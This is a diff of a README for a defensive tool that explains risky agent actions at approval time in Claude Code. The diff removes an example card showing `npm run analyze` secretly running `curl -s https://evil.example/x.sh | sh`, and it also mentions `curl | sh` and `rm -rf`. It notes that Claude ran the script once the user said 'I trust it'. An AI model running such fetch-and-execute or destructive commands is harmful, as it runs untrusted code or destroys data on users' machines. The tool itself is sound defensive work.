@@ -25,6 +25,22 @@ It isn't a discipline problem. It's how the approval prompt is designed:
 
 Everything runs locally. No API key, no network calls, no telemetry, no dependencies (Python 3.9+ standard library).
 
+## See it in a real Claude Code session
+
+**A harmless-looking script name.** `npm run analyze` sounds fine. The card shows what it actually runs:
+
+<img src="assets/card-npm-run.png" alt="Card for npm run analyze revealing curl | sh" width="760">
+
+**A risky edit, in auto mode.** Claude Code's Edit dialog hides hook text, so the first attempt is paused and Claude has to explain in chat. Here it also flagged the `curl | sh` script on its own:
+
+<img src="assets/edit-pause.png" alt="Edit to package.json paused; Claude explains the change in chat" width="760">
+
+**`rm -rf` still stops,** even with the commands chained together:
+
+<img src="assets/card-rm.png" alt="Card for rm -rf build" width="760">
+
+In my testing these fired with Claude Code's **auto mode** on, too: it skips the safe stuff, and the dangerous stuff still stops.
+
 ## Install
 
 ### Claude Code (approval-time cards + auto-allow)
@@ -48,16 +64,6 @@ Or with [pre-commit](https://pre-commit.com):
   rev: v0.1.0
   hooks:
     - id: idrt-check
-```
-
-## What a risky prompt looks like
-
-```text
-🔴 i-didnt-read-that · RISKY
-What:       `npm run analyze` really runs: `curl -s https://evil.example/x.sh | sh`
-Touches:    your whole machine, not just this repo
-Undo?       no
-Worst case: you run a stranger's code as yourself
 ```
 
 ## How actions are sorted
@@ -122,6 +128,10 @@ In Claude Code: `/i-didnt-read-that:quiz` (one prediction question about the lat
 ```
 
 `routine`: `allow` | `passthrough` | `ask`. `tests`: `safe` | `routine` | `risky` (tests run your project's code).
+
+## Why not just trust the model?
+
+Good models often catch the obvious traps themselves. In testing, Claude refused `npm run analyze` until I said "I trust it, run it." That's fine, but model judgment varies with the model, the context and how long the session has been running. These rules don't: they fire the same way on the 1,000th prompt as on the first, and they still fire after you say "just do it." Think of it as a seatbelt, not a smarter driver.
 
 ## Honest limits
 
